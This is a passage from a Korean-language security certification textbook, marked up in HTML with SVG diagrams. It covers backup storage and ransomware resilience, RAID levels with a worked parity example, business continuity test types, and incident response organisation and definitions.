+<figcaption><b>그림 28-15</b> 아카이브 비트(Archive Bit). 증분과 차등의 차이는 "백업 뒤에 비트를 지우는가"로 구현된다.</figcaption>
+</figure>
+
+<h3>백업 매체의 보관: 소산과 3-2-1</h3>
+
+<p>백업을 같은 건물에 두면 화재 한 번에 원본과 백업을 함께 잃는다. 백업 매체를 원격지에 옮겨 보관하는 것을 <strong>소산</strong>(Off-site Storage)이라고 한다. 흔히 쓰는 경험 규칙이 <strong>3-2-1 규칙</strong>이다. 데이터 사본을 3개(원본 포함) 두고, 2가지 이상의 다른 매체에, 그중 1개는 다른 장소에 둔다. 랜섬웨어가 네트워크로 닿는 백업까지 암호화하는 일이 흔해지면서, 사본 하나는 <strong>오프라인</strong>(네트워크에서 분리)이거나 <strong>변경 불가</strong>(Immutable, 정해진 기간 동안 지우거나 고칠 수 없게 설정한 저장소)여야 한다는 조건이 더해졌다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 260" role="img" aria-labelledby="f16t" xmlns="http://www.w3.org/2000/svg"><title id="f16t">랜섬웨어가 온라인 백업까지 암호화하는 경우와 오프라인 사본</title><defs><marker id="b28-16" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="30" width="150" height="56" rx="6" class="bx-cipher"/><text x="95" y="54" class="t-c t-b">감염 PC</text><text x="95" y="74" class="t-c t-s">랜섬웨어 실행</text>
+<rect x="250" y="20" width="160" height="40" rx="6" class="bx-cipher"/><text x="330" y="45" class="t-c">파일 서버 원본</text>
+<rect x="250" y="76" width="160" height="40" rx="6" class="bx-cipher"/><text x="330" y="101" class="t-c">공유 폴더 백업(NAS)</text>
+<rect x="250" y="132" width="160" height="40" rx="6" class="bx-cipher"/><text x="330" y="157" class="t-c">동기화된 복제본</text>
+<path d="M170 50 L248 40" class="ln-bad" marker-end="url(#b28-16)"/><path d="M170 64 L248 94" class="ln-bad" marker-end="url(#b28-16)"/><path d="M170 76 L248 148" class="ln-bad" marker-end="url(#b28-16)"/>
+<text x="460" y="96" class="t-bad">전부 암호화됨</text>
+<rect x="250" y="196" width="160" height="44" rx="6" class="bx-proc"/><text x="330" y="216" class="t-c">오프라인·변경 불가</text><text x="330" y="232" class="t-c t-s">백업 사본</text>
+<path d="M170 86 L230 190" class="ln-bad-dash"/><text x="200" y="186" class="t-e t-sb">닿지 못함</text>
+<rect x="470" y="190" width="240" height="56" rx="6" class="bx-note"/><text x="590" y="212" class="t-c t-s">복구 가능. 단, 감염 이전 시점의</text><text x="590" y="230" class="t-c t-s">사본인지 확인하고 복원한다</text>
+</svg>
+<figcaption><b>그림 28-16</b> 네트워크로 닿는 백업과 실시간 복제본은 랜섬웨어 앞에서 원본과 같은 운명이 된다. 마지막 방어선은 공격자가 닿을 수 없는 사본이다.</figcaption>
+</figure>
+
+<p>보관 주기를 체계적으로 돌리는 방법으로 <strong>GFS</strong>(Grandfather-Father-Son, 할아버지-아버지-아들) 순환이 있다. 매일 백업(아들)은 일주일, 주간 백업(아버지)은 한 달, 월간 백업(할아버지)은 일 년처럼 세대마다 보관 기간을 달리 둬서, 적은 매체로 먼 과거 시점까지 되돌릴 수 있게 한다. 침입이나 데이터 오염을 몇 주 뒤에 알아채는 경우가 많기 때문에, 오래된 시점의 백업이 남아 있어야 깨끗한 시점으로 돌아갈 수 있다.</p>
+
+<h3>원격 데이터 전송 방식</h3>
+
+<table>
+<thead><tr><th>방식</th><th>뜻</th><th>RPO</th></tr></thead>
+<tbody>
+<tr><th>전자 볼팅<br>(Electronic Vaulting)</th><td>백업 데이터를 통신망으로 원격지에 <strong>일괄(배치)</strong> 전송. 테이프를 차로 나르던 일을 회선으로 대신한다.</td><td>전송 주기만큼(시간~일)</td></tr>
+<tr><th>원격 저널링<br>(Remote Journaling)</th><td>DB의 트랜잭션 로그(저널)를 거의 실시간으로 원격지에 전송. 원격지는 백업 위에 로그를 다시 적용한다.</td><td>분 단위 이하</td></tr>
+<tr><th>DB 섀도잉<br>(Database Shadowing)</th><td>원격지에 DB 사본(그림자)을 두고 변경을 실시간으로 반영. 사본을 여러 개 둘 수 있다.</td><td>0에 가까움</td></tr>
+</tbody>
+</table>
+
+<h3>동기식·비동기식 복제</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="f17t" xmlns="http://www.w3.org/2000/svg"><title id="f17t">동기식 복제와 비동기식 복제의 메시지 순서</title><defs><marker id="a28-17" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="180" y="20" class="t-c t-b">동기식(Synchronous)</text><text x="540" y="20" class="t-c t-b">비동기식(Asynchronous)</text>
+<text x="50" y="44" class="t-c t-s">앱</text><text x="180" y="44" class="t-c t-s">주 저장소</text><text x="310" y="44" class="t-c t-s">원격 저장소</text>
+<path d="M50 52 V175 M180 52 V175 M310 52 V175" class="ln-thin"/>
+<path d="M50 70 H178" class="ln" marker-end="url(#a28-17)"/><text x="115" y="64" class="t-c t-s">① 쓰기</text>
+<path d="M180 95 H308" class="ln" marker-end="url(#a28-17)"/><text x="245" y="89" class="t-c t-s">② 복제</text>
+<path d="M310 130 H182" class="ln" marker-end="url(#a28-17)"/><text x="245" y="124" class="t-c t-s">③ 원격 완료</text>
+<path d="M180 160 H52" class="ln" marker-end="url(#a28-17)"/><text x="115" y="154" class="t-c t-s">④ 완료 응답</text>
+<text x="180" y="200" class="t-c t-s">양쪽에 쓴 뒤에야 응답</text><text x="180" y="220" class="t-c t-b">RPO ≈ 0, 응답 지연↑</text><text x="180" y="240" class="t-c t-s">거리가 멀면 성능 저하</text>
+<text x="410" y="44" class="t-c t-s">앱</text><text x="540" y="44" class="t-c t-s">주 저장소</text><text x="670" y="44" class="t-c t-s">원격 저장소</text>
+<path d="M410 52 V175 M540 52 V175 M670 52 V175" class="ln-thin"/>
+<path d="M410 70 H538" class="ln" marker-end="url(#a28-17)"/><text x="475" y="64" class="t-c t-s">① 쓰기</text>
+<path d="M540 95 H412" class="ln" marker-end="url(#a28-17)"/><text x="475" y="89" class="t-c t-s">② 즉시 응답</text>
+<path d="M540 140 H668" class="ln-dash" marker-end="url(#a28-17)"/><text x="605" y="134" class="t-c t-s">③ 나중에 복제</text>
+<text x="540" y="200" class="t-c t-s">원격 반영 전에 장애가 나면</text><text x="540" y="220" class="t-c t-b">그만큼 손실(RPO &gt; 0)</text><text x="540" y="240" class="t-c t-s">원거리에도 성능 영향 작음</text>
+<text x="360" y="284" class="t-c t-s">그래서 가까운 곳은 동기식, 먼 재해 복구 센터는 비동기식으로 두는 조합이 흔하다</text>
+</svg>
+<figcaption><b>그림 28-17</b> 동기식 복제는 원격 쓰기 완료를 기다린 뒤 응답하므로 데이터 손실이 없지만 거리만큼 느려진다. 비동기식은 빠르지만 아직 건너가지 않은 데이터를 잃을 수 있다.</figcaption>
+</figure>
+
+<h3>RAID</h3>
+
+<p><strong>RAID</strong>(Redundant Array of Independent Disks)는 여러 디스크를 묶어 하나처럼 쓰면서 성능이나 내결함성을 얻는 기술이다. 데이터를 여러 디스크에 나눠 쓰는 <strong>스트라이핑</strong>(Striping), 같은 데이터를 두 디스크에 쓰는 <strong>미러링</strong>(Mirroring), 데이터의 XOR 값을 따로 저장해 한 디스크를 잃어도 계산으로 되살리는 <strong>패리티</strong>(Parity)를 조합한다. 이름의 I는 원래 Inexpensive(값싼)였다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 280" role="img" aria-labelledby="f18t" xmlns="http://www.w3.org/2000/svg"><title id="f18t">RAID 0, 1, 5의 블록 배치</title><defs></defs>
+<text x="100" y="22" class="t-c t-b">RAID 0 (스트라이핑)</text>
+<rect x="30" y="34" width="60" height="150" rx="6" class="bx"/><rect x="110" y="34" width="60" height="150" rx="6" class="bx"/>
+<rect x="38" y="44" width="44" height="28" rx="3" class="bx-plain"/><text x="60" y="63" class="t-c t-s">A1</text><rect x="118" y="44" width="44" height="28" rx="3" class="bx-plain"/><text x="140" y="63" class="t-c t-s">A2</text>
+<rect x="38" y="80" width="44" height="28" rx="3" class="bx-plain"/><text x="60" y="99" class="t-c t-s">A3</text><rect x="118" y="80" width="44" height="28" rx="3" class="bx-plain"/><text x="140" y="99" class="t-c t-s">A4</text>
+<text x="100" y="206" class="t-c t-s">빠름, 용량 100%</text><text x="100" y="224" class="t-c t-bad">하나 고장 = 전부 손실</text>
+<text x="330" y="22" class="t-c t-b">RAID 1 (미러링)</text>
+<rect x="260" y="34" width="60" height="150" rx="6" class="bx"/><rect x="340" y="34" width="60" height="150" rx="6" class="bx"/>
+<rect x="268" y="44" width="44" height="28" rx="3" class="bx-plain"/><text x="290" y="63" class="t-c t-s">A1</text><rect x="348" y="44" width="44" height="28" rx="3" class="bx-plain"/><text x="370" y="63" class="t-c t-s">A1</text>
+<rect x="268" y="80" width="44" height="28" rx="3" class="bx-plain"/><text x="290" y="99" class="t-c t-s">A2</text><rect x="348" y="80" width="44" height="28" rx="3" class="bx-plain"/><text x="370" y="99" class="t-c t-s">A2</text>
+<text x="330" y="206" class="t-c t-s">용량 50%</text><text x="330" y="224" class="t-c t-s">한 디스크 고장 견딤</text>
+<text x="580" y="22" class="t-c t-b">RAID 5 (분산 패리티)</text>
+<rect x="470" y="34" width="60" height="150" rx="6" class="bx"/><rect x="550" y="34" width="60" height="150" rx="6" class="bx"/><rect x="630" y="34" width="60" height="150" rx="6" class="bx"/>
+<rect x="478" y="44" width="44" height="28" rx="3" class="bx-plain"/><text x="500" y="63" class="t-c t-s">A1</text><rect x="558" y="44" width="44" height="28" rx="3" class="bx-plain"/><text x="580" y="63" class="t-c t-s">A2</text><rect x="638" y="44" width="44" height="28" rx="3" class="bx-key"/><text x="660" y="63" class="t-c t-s">Ap</text>
+<rect x="478" y="80" width="44" height="28" rx="3" class="bx-plain"/><text x="500" y="99" class="t-c t-s">B1</text><rect x="558" y="80" width="44" height="28" rx="3" class="bx-key"/><text x="580" y="99" class="t-c t-s">Bp</text><rect x="638" y="80" width="44" height="28" rx="3" class="bx-plain"/><text x="660" y="99" class="t-c t-s">B2</text>
+<rect x="478" y="116" width="44" height="28" rx="3" class="bx-key"/><text x="500" y="135" class="t-c t-s">Cp</text><rect x="558" y="116" width="44" height="28" rx="3" class="bx-plain"/><text x="580" y="135" class="t-c t-s">C1</text><rect x="638" y="116" width="44" height="28" rx="3" class="bx-plain"/><text x="660" y="135" class="t-c t-s">C2</text>
+<text x="580" y="206" class="t-c t-s">용량 (n−1)/n, 최소 3개</text><text x="580" y="224" class="t-c t-s">한 디스크 고장 견딤</text>
+<text x="360" y="262" class="t-c t-s">패리티(노란 칸)를 한 디스크에 몰지 않고 돌려 가며 둔다 → 패리티 디스크 병목을 없앤다(RAID 4와의 차이)</text>
+</svg>
+<figcaption><b>그림 28-18</b> RAID 0·1·5의 배치. RAID 0은 이름과 달리 중복(Redundant)이 없다.</figcaption>
+</figure>
+
+<figure class="fig">
+<svg viewBox="0 0 720 230" role="img" aria-labelledby="f19t" xmlns="http://www.w3.org/2000/svg"><title id="f19t">RAID 5 패리티로 고장 디스크 복원 계산</title><defs><marker id="a28-19" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="180" y="24" class="t-c t-b">① 쓸 때: 패리티 계산</text>
+<text x="40" y="56" class="t-m">D1 = 1010</text><text x="40" y="80" class="t-m">D2 = 0110</text><text x="40" y="104" class="t-m">D3 = 0011</text>
+<path d="M40 114 H200" class="ln-thin"/>
+<text x="40" y="136" class="t-m t-b">P  = 1111</text>
+<text x="220" y="80" class="t-s">P = D1 ⊕ D2 ⊕ D3</text>
+<text x="220" y="100" class="t-s">1010⊕0110=1100</text><text x="220" y="120" class="t-s">1100⊕0011=1111</text>
+<rect x="390" y="40" width="320" height="110" rx="8" class="bx-cipher"/>
+<text x="550" y="64" class="t-c t-b">② D2 디스크 고장</text>
+<text x="410" y="92" class="t-m">D2 = D1 ⊕ D3 ⊕ P</text>
+<text x="410" y="116" class="t-m">   = 1010⊕0011⊕1111</text>
+<text x="410" y="140" class="t-m t-b">   = 0110  (원래 값)</text>
+<path d="M340 95 H388" class="ln" marker-end="url(#a28-19)"/>
+<text x="360" y="186" class="t-c t-s">XOR은 같은 값을 두 번 하면 사라진다(x ⊕ x = 0). 그래서 남은 값을 모두 XOR하면 빠진 하나가 나온다.</text>
+<text x="360" y="210" class="t-c t-s">두 개가 동시에 고장 나면 미지수가 둘이라 복원할 수 없다 → RAID 6은 패리티를 두 개 둔다.</text>
+</svg>
+<figcaption><b>그림 28-19</b> 4비트 값으로 본 RAID 5 복원. 1010 ⊕ 0011 = 1001, 1001 ⊕ 1111 = 0110으로 잃은 D2가 그대로 나온다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>레벨</th><th>방식</th><th>최소 디스크</th><th>2TB × 4개일 때 쓸 수 있는 용량</th><th>견디는 고장</th></tr></thead>
+<tbody>
+<tr><th>RAID 0</th><td>스트라이핑</td><td class="c">2</td><td>8TB</td><td>없음</td></tr>
+<tr><th>RAID 1</th><td>미러링</td><td class="c">2</td><td>2TB(4개 모두 같은 내용을 담을 때)</td><td>1개만 살아 있으면 됨</td></tr>
+<tr><th>RAID 3</th><td>바이트 단위 스트라이핑 + 전용 패리티 디스크 1개</td><td class="c">3</td><td>6TB = (4−1) × 2</td><td>1개</td></tr>
+<tr><th>RAID 4</th><td>블록 단위 스트라이핑 + 전용 패리티 디스크 1개. 모든 쓰기가 패리티 디스크에 몰려 병목이 된다</td><td class="c">3</td><td>6TB = (4−1) × 2</td><td>1개</td></tr>
+<tr><th>RAID 5</th><td>스트라이핑 + 분산 패리티 1개</td><td class="c">3</td><td>6TB = (4−1) × 2</td><td>1개</td></tr>
+<tr><th>RAID 6</th><td>스트라이핑 + 분산 패리티 2개</td><td class="c">4</td><td>4TB = (4−2) × 2</td><td>2개</td></tr>
+<tr><th>RAID 1+0 (10)</th><td>미러 쌍을 스트라이핑</td><td class="c">4</td><td>4TB</td><td>쌍마다 1개(최소 1개 보장)</td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="deep"><strong>심화 — RAID 5 재구성 중의 위험</strong>
+<p>RAID 5는 한 디스크가 고장 난 뒤 새 디스크로 교체해 나머지 디스크를 전부 읽어 재구성(리빌드)하는 동안 보호가 없다. 대용량 디스크일수록 재구성이 길어지고, 그 사이 다른 디스크에서 읽기 오류가 하나만 나도 해당 스트라이프를 복원할 수 없다. 같은 시기에 산 같은 모델 디스크는 수명도 비슷해서 연쇄 고장이 드물지 않다. 대용량 배열에서 RAID 6이나 RAID 10을 권하는 이유다. 어느 경우든 RAID는 <strong>장치 고장</strong>에 대한 가용성 대책일 뿐이다. 삭제·덮어쓰기·암호화 같은 논리적 손상은 모든 디스크에 그대로 반영되므로 백업이 따로 있어야 한다.</p>
+</div>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>증분은 "<strong>직전 백업</strong> 이후", 차등은 "<strong>마지막 전체 백업</strong> 이후". 복원 세트는 증분 = 전체 + 증분 전부, 차등 = 전체 + 마지막 차등 하나.</li>
+<li>"RAID 1로 미러링하면 백업이 필요 없다"는 틀리다. 실수로 지운 파일과 랜섬웨어 암호화도 즉시 미러된다. 스냅샷도 같은 저장장치에 있으면 장치와 함께 잃는다.</li>
+<li>RAID 0은 내결함성이 <strong>없다</strong>. 디스크가 늘수록 하나라도 고장 날 확률이 커져 오히려 위험해진다.</li>
+<li>동기식 복제 = RPO 0에 가깝지만 거리 제약, 비동기식 = 거리 자유롭지만 RPO &gt; 0.</li>
+<li>백업은 <strong>복원 시험</strong>을 해 봐야 백업이다. 매체 손상, 암호화 키 분실, 복원 절차 미숙으로 실패하는 일이 많다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 7 -->
+<h2 id="s7">7. 계획의 테스트·훈련·유지보수</h2>
+
+<div class="motive"><strong>왜 시험해야 하나</strong>
+처음 쓴 BCP는 거의 언제나 틀린 곳이 있다. 연락망의 번호가 바뀌었고, 백업 테이프는 복원이 안 되고, 대체 사이트의 장비는 새 소프트웨어를 돌리지 못한다. 이런 문제를 실제 재해 날에 발견하면 늦다. 그렇다고 매번 주 센터를 꺼 보는 것은 그 자체로 재해를 일으킬 위험이 있다. 그래서 문서만 훑는 가벼운 시험부터 실제로 멈춰 보는 무거운 시험까지 단계가 생겼다.
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="f20t" xmlns="http://www.w3.org/2000/svg"><title id="f20t">BCP 테스트 종류와 업무 영향의 크기</title><defs><marker id="a28-20" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="220" width="130" height="50" rx="6" class="bx-plain"/><text x="85" y="242" class="t-c t-b">체크리스트</text><text x="85" y="260" class="t-c t-s">문서 검토·배포</text>
+<rect x="160" y="180" width="130" height="90" rx="6" class="bx-plain"/><text x="225" y="204" class="t-c t-b">구조적</text><text x="225" y="222" class="t-c t-b">워크스루</text><text x="225" y="244" class="t-c t-s">회의실 탁상 훈련</text>
+<rect x="300" y="140" width="130" height="130" rx="6" class="bx-key"/><text x="365" y="164" class="t-c t-b">시뮬레이션</text><text x="365" y="186" class="t-c t-s">시나리오대로</text><text x="365" y="204" class="t-c t-s">실제 절차 수행</text><text x="365" y="222" class="t-c t-s">(운영 중단 없음)</text>
+<rect x="440" y="100" width="130" height="170" rx="6" class="bx-proc"/><text x="505" y="124" class="t-c t-b">병행 테스트</text><text x="505" y="146" class="t-c t-s">대체 사이트를</text><text x="505" y="164" class="t-c t-s">실제로 가동,</text><text x="505" y="182" class="t-c t-s">주 사이트도 계속</text><text x="505" y="200" class="t-c t-s">운영하며 결과 비교</text>
+<rect x="580" y="60" width="130" height="210" rx="6" class="bx-cipher"/><text x="645" y="84" class="t-c t-b">완전 중단</text><text x="645" y="106" class="t-c t-s">주 사이트를</text><text x="645" y="124" class="t-c t-s">실제로 멈추고</text><text x="645" y="142" class="t-c t-s">대체 사이트로만</text><text x="645" y="160" class="t-c t-s">운영</text>
+<path d="M20 40 H700" class="ln" marker-end="url(#a28-20)"/><text x="360" y="30" class="t-c t-s">현실성·신뢰도 ↑ · 비용 ↑ · 업무 중단 위험 ↑</text>
+<text x="360" y="292" class="t-c t-s">가벼운 것부터 차례로 통과한 뒤 무거운 시험으로 올라간다</text>
+</svg>
+<figcaption><b>그림 28-20</b> BCP·DRP 테스트 다섯 가지. 오른쪽으로 갈수록 실제에 가깝고 위험하다. 완전 중단 테스트(Full-Interruption Test)는 경영진 승인 아래 드물게 한다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>테스트</th><th>하는 일</th><th>장점</th><th>한계</th></tr></thead>
+<tbody>
+<tr><th>체크리스트 테스트<br>(Checklist Test)</th><td>계획서를 각 부서에 배포해 자기 부분이 맞는지 검토</td><td>비용이 거의 없음</td><td>실제로 되는지는 모름</td></tr>
+<tr><th>구조적 워크스루<br>(Structured Walk-through)</th><td>담당자들이 모여 시나리오를 놓고 단계별로 말로 따라가 봄. 탁상 훈련(Tabletop Exercise)이라고도 한다</td><td>역할 간 빈틈·충돌 발견</td><td>장비·시간 문제는 못 찾음</td></tr>
+<tr><th>시뮬레이션 테스트<br>(Simulation Test)</th><td>가상 재해를 정해 실제 절차를 수행해 봄(운영 시스템은 그대로)</td><td>절차 숙달, 소요 시간 측정</td><td>대체 설비의 실제 부하는 확인 못 함</td></tr>
+<tr><th>병행 테스트<br>(Parallel Test)</th><td>대체 사이트에서 실제 시스템을 띄워 실제 데이터를 처리하고, 주 사이트 결과와 비교</td><td>대체 설비의 실제 동작 확인, 주 업무 영향 없음</td><td>비용이 큼</td></tr>
+<tr><th>완전 중단 테스트<br>(Full-Interruption Test)</th><td>주 사이트를 실제로 멈추고 대체 사이트로만 운영</td><td>가장 확실한 검증</td><td>실패하면 그 자체가 재해. 가장 위험하고 비쌈</td></tr>
+</tbody>
+</table>
+</div>
+
+<p>테스트와 함께 <strong>훈련</strong>(Training, 담당자가 자기 역할을 수행할 수 있도록 가르치는 것)과 <strong>인식 제고</strong>(Awareness, 전 직원이 계획의 존재와 대피·보고 방법을 아는 것)가 필요하다. 계획 <strong>유지보수</strong>는 정기 검토(예: 연 1회 이상)와 함께, 조직 개편·시스템 교체·사업장 이전·테스트에서 발견된 문제가 생길 때마다 수시로 한다. 계획서는 버전을 관리하고 옛 사본을 회수해 담당자가 낡은 절차를 따르지 않게 한다.</p>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>업무 영향 순서: 체크리스트 &lt; 워크스루 &lt; 시뮬레이션 &lt; 병행 &lt; 완전 중단. "병행 테스트는 주 사이트를 멈춘다"는 틀리다. 주 사이트를 멈추는 것은 완전 중단 테스트뿐이다.</li>
+<li>테스트의 목적은 "합격"이 아니라 <strong>계획의 결함을 찾는 것</strong>이다. 발견된 문제는 계획에 반영해야 테스트가 끝난다.</li>
+<li>BCP 테스트 결과는 경영진에게 보고한다. 계획의 최종 책임은 경영진에게 있다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 8 -->
+<h2 id="s8">8. 침해사고와 대응 조직</h2>
+
+<div class="motive"><strong>왜 별도 절차가 필요한가</strong>
+BCP는 "업무가 멈췄다"는 결과에서 출발한다. 그런데 해킹은 업무를 멈추지 않고 조용히 진행되는 경우가 많고, 멈춘 서버를 백업으로 되살리는 순간 공격자의 흔적(증거)과 침입 경로가 함께 지워진다. 같은 취약점(Vulnerability)이 그대로 남아 있으면 복구한 서버가 다시 뚫린다. 그래서 보안 사고에는 "누가 어떻게 들어왔는지 밝히고, 증거를 지키고, 침입 경로를 막은 뒤 복구한다"는 별도의 절차가 필요했다. 1988년 인터넷 웜 사건을 계기로 사고 대응을 전담하는 조직(CERT)이 처음 생겼다.
+</div>
+
+<p><strong>보안 이벤트</strong>(Security Event)는 시스템이나 네트워크에서 관찰되는, 보안과 관련될 수 있는 모든 사건이다(로그인 실패 한 번, 방화벽[Firewall] 차단 한 건). <strong>침해사고</strong>(Security Incident)는 그 가운데 보안 정책(Security Policy)을 위반했거나 정보 자산(Information Asset)의 기밀성(Confidentiality)·무결성(Integrity)·가용성을 실제로 해쳤거나 해칠 임박한 위협이 있는 사건이다. 정보통신망법(제2조 제1항 제7호)은 침해사고를 다음 두 가지 방법으로 정보통신망 또는 이와 관련된 정보시스템을 공격하는 행위로 인하여 발생한 사태로 정의한다. ① 해킹, 컴퓨터바이러스, 논리폭탄, 메일폭탄, 서비스 거부 또는 고출력 전자기파 등의 방법, ② 정보통신망의 정상적인 보호·인증 절차를 우회하여 정보통신망에 접근할 수 있도록 하는 프로그램이나 기술적 장치 등을 설치하는 방법. ②는 <strong>백도어</strong>(Backdoor) 설치를 가리킨다. 법 정의가 ①만 있는 것으로 외우면 "백도어 설치는 침해사고가 아니다" 같은 선지에 걸린다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 250" role="img" aria-labelledby="f21t" xmlns="http://www.w3.org/2000/svg"><title id="f21t">이벤트에서 침해사고로 좁혀지는 과정</title><defs><marker id="a28-21" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<path d="M40 30 H680 L560 110 H160 Z" class="bx-plain"/>
+<text x="360" y="58" class="t-c t-b">이벤트: 하루 수백만 건</text><text x="360" y="80" class="t-c t-s">로그인 실패, 방화벽 차단, 포트 스캔, 파일 변경</text>
+<path d="M160 116 H560 L470 180 H250 Z" class="bx-key"/>
+<text x="360" y="142" class="t-c t-b">경보(Alert): 수십 건</text><text x="360" y="162" class="t-c t-s">탐지 규칙·상관 분석이 걸러 낸 것</text>
+<path d="M250 186 H470 L420 236 H300 Z" class="bx-cipher"/>
+<text x="360" y="208" class="t-c t-b">침해사고: 몇 건</text><text x="360" y="226" class="t-c t-s">분석으로 확인</text>
+<text x="40" y="160" class="t-s">SIEM·IDS가 거름</text><text x="560" y="210" class="t-s">분석가가 판정</text>
+</svg>
+<figcaption><b>그림 28-21</b> 이벤트 → 경보 → 사고. 모든 이벤트가 사고는 아니다. 경보 가운데 실제 사고가 아닌 것은 오탐(False Positive)이고, 사고인데 경보가 안 뜬 것은 미탐(False Negative)이다.</figcaption>
+</figure>
+
+<h3>대응 조직</h3>
+
+<p><strong>침해사고 대응팀</strong>(CSIRT, Computer Security Incident Response Team)은 침해사고의 접수, 분석, 대응, 조정, 재발 방지를 맡는 조직이다. 최초의 팀 이름이 <strong>CERT</strong>(Computer Emergency Response Team)여서 지금도 같은 뜻으로 쓴다. 평소 경보를 24시간 감시하는 <strong>보안 관제 센터</strong>(SOC, Security Operations Center)가 사고를 1차로 걸러 CSIRT에 넘기는 구조가 흔하다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="f22t" xmlns="http://www.w3.org/2000/svg"><title id="f22t">조직 안의 대응 체계와 외부 연계</title><defs><marker id="a28-22" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="110" width="140" height="60" rx="6" class="bx-plain"/><text x="90" y="135" class="t-c t-b">SOC(관제)</text><text x="90" y="155" class="t-c t-s">24시간 경보 감시</text>
+<rect x="230" y="110" width="160" height="60" rx="6" class="bx-proc"/><text x="310" y="135" class="t-c t-b">CSIRT</text><text x="310" y="155" class="t-c t-s">분석·대응·조정</text>
+<path d="M160 140 H228" class="ln" marker-end="url(#a28-22)"/><text x="194" y="132" class="t-c t-s">이관</text>
+<rect x="230" y="20" width="160" height="50" rx="6" class="bx-key"/><text x="310" y="42" class="t-c t-b">경영진·CISO</text><text x="310" y="60" class="t-c t-s">전략 승인·대외 결정</text>
+<path d="M310 110 V72" class="ln" marker-end="url(#a28-22)"/>
+<rect x="20" y="220" width="110" height="50" rx="6" class="bx"/><text x="75" y="250" class="t-c">IT 운영</text>
+<rect x="140" y="220" width="110" height="50" rx="6" class="bx"/><text x="195" y="250" class="t-c">법무</text>
+<rect x="260" y="220" width="110" height="50" rx="6" class="bx"/><text x="315" y="250" class="t-c">홍보</text>
+<rect x="380" y="220" width="110" height="50" rx="6" class="bx"/><text x="435" y="250" class="t-c">인사</text>
+<path d="M310 170 V200 M75 200 H435 M75 200 V218 M195 200 V218 M315 200 V218 M435 200 V218" class="ln-thin"/>
+<rect x="520" y="20" width="190" height="250" rx="8" class="bx-note"/>
+<text x="615" y="44" class="t-c t-b">외부 연계</text>
+<text x="615" y="70" class="t-c t-s">KISA 인터넷침해대응센터</text><text x="615" y="88" class="t-c t-s">(신고·기술 지원, 118)</text>
+<text x="615" y="112" class="t-c t-s">수사기관</text><text x="615" y="130" class="t-c t-s">(형사 대응)</text>
+<text x="615" y="154" class="t-c t-s">개인정보 감독기관</text><text x="615" y="172" class="t-c t-s">(유출 신고)</text>
+<text x="615" y="196" class="t-c t-s">이용자·정보주체</text><text x="615" y="214" class="t-c t-s">(침해·유출 통지)</text>
+<text x="615" y="238" class="t-c t-s">보안업체·ISAC</text><text x="615" y="256" class="t-c t-s">(분석 지원·정보 공유)</text>
+<path d="M390 140 H518" class="ln-dash" marker-end="url(#a28-22)"/>
+</svg>
+<figcaption><b>그림 28-22</b> 사고 대응은 보안팀 혼자 하지 못한다. 법무(증거·법적 대응), 홍보(공지), 인사(내부자 사고), IT 운영(격리·복구)이 함께 움직이고, 대외 신고와 협력 창구, 이용자에게 알리는 경로도 미리 정해 둔다.</figcaption>
+</figure>
+
+<table>
+<thead><tr><th>CSIRT 운영 형태</th><th>특징</th></tr></thead>
+<tbody>
+<tr><th>중앙 집중형</th><td>하나의 팀이 조직 전체 사고를 처리. 작은 조직, 한 지역 조직에 맞다.</td></tr>
+<tr><th>분산형</th><td>사업장·계열사마다 팀을 두고 각자 처리. 지역이 넓은 조직에 맞지만 정보 공유가 과제다.</td></tr>
+<tr><th>조정형</th><td>중앙 팀이 직접 처리하기보다 여러 팀을 조율하고 지원(예: 국가 CERT, 그룹 지주사 CERT).</td></tr>
+</tbody>
+</table>
+
+<h3>사고의 분류와 우선순위</h3>
+
+<p>사고 유형은 악성코드(Malware) 감염, 웹 해킹(웹셸[Web Shell] 업로드, 홈페이지 변조), 서비스 거부, 랜섬웨어, 계정 도용, 내부자 정보 유출, 지능형 지속 위협(APT, Advanced Persistent Threat) 등으로 나눈다. 여러 사고가 동시에 나면 <strong>업무 영향</strong>(서비스가 얼마나 멈췄나), <strong>정보 영향</strong>(어떤 데이터가 유출·변조됐나), <strong>복구 가능성</strong>(되돌릴 수 있나, 얼마나 걸리나)으로 우선순위를 정한다. 공격이 얼마나 정교한지보다 조직에 미치는 영향이 기준이다.</p>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>"모든 보안 이벤트는 침해사고다"는 틀리다. 사고는 이벤트 가운데 정책 위반이나 실제 피해(또는 임박한 위협)가 있는 것이다.</li>
+<li>CERT와 CSIRT는 같은 기능의 조직을 가리키는 이름이다. SOC는 감시(탐지) 중심, CSIRT는 대응 중심이다.</li>
